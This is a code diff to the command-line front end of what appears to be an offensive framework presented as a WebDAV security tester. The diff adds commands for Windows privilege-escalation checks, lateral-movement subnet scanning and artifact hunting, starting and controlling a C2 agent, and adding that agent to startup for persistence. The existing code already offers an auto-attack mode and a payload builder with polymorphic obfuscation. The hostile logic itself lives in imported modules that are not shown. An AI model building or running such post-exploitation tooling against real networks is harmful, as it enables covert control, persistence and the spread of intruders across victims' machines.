@@ -6,6 +6,13 @@ import sys
 import textwrap
 import time
 from shutil import copyfile
+import platform
+from LureCraft.snare.snare import Snare
+from LureCraft.lateral_movement.scanner import NetworkScanner
+from LureCraft.lateral_movement.artifact_finder import ArtifactFinder
+from LureCraft.persistence import add_to_startup
+from agent import start_agent
+from c2_controller import C2Controller
 
 # Assuming other modules are in the same directory or PYTHONPATH
 from webdav_security_tester import WebDAVSecurityTester
@@ -131,6 +138,41 @@ def auto_attack(args):
         logger.warning("Auto-attack finished, but report generation failed or no results to report.")
 
 
+def run_snare_checks(args):
+    """
+    Executes the Snare post-exploitation module.
+    """
+    logger.info("Running Snare post-exploitation checks for Windows local privilege escalation...")
+    # In a real scenario, dev_mode would be False. This allows testing on non-Windows.
+    is_dev = platform.system() != "Windows" or args.dev_mode
+    snare = Snare(dev_mode=is_dev)
+    snare.run_checks()
+    print("\n--- Snare Module Results ---")
+    print(snare.to_json())
+    print("--------------------------\n")
+
+def run_lateral_movement_scan(args):
+    """
+    Executes the lateral movement network scan.
+    """
+    logger.info(f"Starting network scan for lateral movement targets on subnet: {args.subnet}")
+    scanner = NetworkScanner()
+    results = scanner.scan_subnet(args.subnet)
+    print("\n--- Lateral Movement Network Scan Results ---")
+    print(json.dumps(results, indent=4))
+    print("-------------------------------------------\n")
+
+def run_artifact_finder(args):
+    """
+    Executes the lateral movement artifact finder.
+    """
+    logger.info("Searching for artifacts that could facilitate lateral movement...")
+    finder = ArtifactFinder()
+    finder.find_all()
+    print("\n--- Lateral Movement Artifact Finder Results ---")
+    print(finder.to_json())
+    print("----------------------------------------------\n")
+
 def main():
     """Main entry point for the Enhanced WebDAV Security Testing tool CLI."""
     parser = argparse.ArgumentParser(
@@ -203,6 +245,37 @@ def main():
     build_parser.add_argument('--var2', required=True, help='Value for placeholder ##V2## (e.g., C2 Port).')
     build_parser.add_argument('--polymorphic', action='store_true', help='Enable polymorphic obfuscation for C/C++ templates.')
 
+    # --- Snare Command ---
+    snare_parser = subparsers.add_parser("snare", help="Run post-exploitation checks for local privilege escalation.")
+    snare_parser.add_argument("--dev-mode", action="store_true", help="Force mock data for testing, even on Windows.")
+
+    # --- Lateral Movement Command ---
+    lat_parser = subparsers.add_parser("lateral-movement", help="Tools for lateral movement.")
+    lat_subparsers = lat_parser.add_subparsers(dest="lat_command", help="Lateral movement commands")
+    lat_subparsers.required = True
+    scan_parser = lat_subparsers.add_parser("scan-network", help="Scan the local network for targets.")
+    scan_parser.add_argument("--subnet", required=True, help="The subnet to scan (e.g., 192.168.1.0/24).")
+    find_parser = lat_subparsers.add_parser("find-artifacts", help="Find artifacts for lateral movement.")
+
+    # --- Agent Command ---
+    agent_parser = subparsers.add_parser("agent", help="Start the C2 agent.")
+    agent_parser.add_argument("--host", default="0.0.0.0", help="Host to bind the agent to.")
+    agent_parser.add_argument("--port", type=int, default=8888, help="Port to run the agent on.")
+    agent_parser.add_argument("--token", default="your-secret-token", help="Authentication token for the C2.")
+    agent_parser.add_argument("--tls", action="store_true", help="Enable TLS for the C2 server.")
+
+    # --- Persist Command ---
+    persist_parser = subparsers.add_parser("persist", help="Add the agent to startup for persistence.")
+    persist_parser.add_argument("--script", required=True, help="The full path to the agent script (e.g., C:\\path\\to\\agent.py).")
+
+    # --- Control Command ---
+    control_parser = subparsers.add_parser("control", help="Control a running C2 agent.")
+    control_subparsers = control_parser.add_subparsers(dest="control_command", help="Control commands")
+    control_subparsers.required = True
+    shutdown_parser = control_subparsers.add_parser("shutdown", help="Shutdown the C2 agent.")
+    shutdown_parser.add_argument("--target", required=True, help="The base URL of the agent (e.g., https://127.0.0.1:8888).")
+    shutdown_parser.add_argument("--token", required=True, help="The C2 authentication token.")
+
     # --- Auto-Attack Command ---
     auto_attack_parser = subparsers.add_parser("auto-attack", help="Automatically scan a target, find vulnerabilities, and generate payloads.")
     auto_attack_parser.add_argument('--target', required=True, help='The target IP address or hostname to scan.')
@@ -221,6 +294,32 @@ def main():
         logging.getLogger().setLevel(getattr(logging, args.log_level.upper()))
 
     # --- Command Handling ---
+
+    if args.command == "snare":
+        run_snare_checks(args)
+        sys.exit(0)
+
+    if args.command == "lateral-movement":
+        if args.lat_command == "scan-network":
+            run_lateral_movement_scan(args)
+        elif args.lat_command == "find-artifacts":
+            run_artifact_finder(args)
+        sys.exit(0)
+
+    if args.command == "agent":
+        start_agent(host=args.host, port=args.port, token=args.token, use_tls=args.tls)
+        sys.exit(0)
+
+    if args.command == "persist":
+        add_to_startup(args.script)
+        sys.exit(0)
+
+    if args.command == "control":
+        controller = C2Controller(args.target, args.token)
+        if args.control_command == "shutdown":
+            result = controller.shutdown()
+            print(json.dumps(result, indent=4))
+        sys.exit(0)
 
     if args.command == "serve":
         server = DAVServer(root_path=args.dir, host=args.host, port=args.port, use_tls=args.tls)
